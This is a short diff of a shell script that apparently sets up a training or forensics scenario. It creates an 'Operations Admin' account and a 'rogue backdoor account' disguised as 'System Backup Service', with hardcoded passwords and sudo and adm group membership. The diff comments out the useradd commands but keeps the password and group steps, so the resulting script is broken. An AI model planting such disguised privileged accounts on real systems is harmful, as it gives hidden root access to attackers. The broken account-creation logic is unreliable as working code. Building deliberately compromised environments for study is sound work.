@@ -108,12 +108,12 @@ EOF
 
 log_info "Step 3/9: Creating normal admin account (${ADMIN_USER}) and rogue backdoor account (${ROGUE_USER})..."
 if ! id "${ADMIN_USER}" >/dev/null 2>&1; then
-  useradd -m -u "${ADMIN_UID}" -s /bin/bash -c "Operations Admin" "${ADMIN_USER}"
+  #useradd -m -u "${ADMIN_UID}" -s /bin/bash -c "Operations Admin" "${ADMIN_USER}"
   echo "${ADMIN_USER}:OpsAdmin2025!" | chpasswd
 fi
 
 if ! id "${ROGUE_USER}" >/dev/null 2>&1; then
-  useradd -m -u "${ROGUE_UID}" -s /bin/bash -c "System Backup Service" "${ROGUE_USER}"
+  #useradd -m -u "${ROGUE_UID}" -s /bin/bash -c "System Backup Service" "${ROGUE_USER}"
   echo "${ROGUE_USER}:BackupSvc#99" | chpasswd
 fi
 usermod -aG sudo,adm "${ROGUE_USER}"
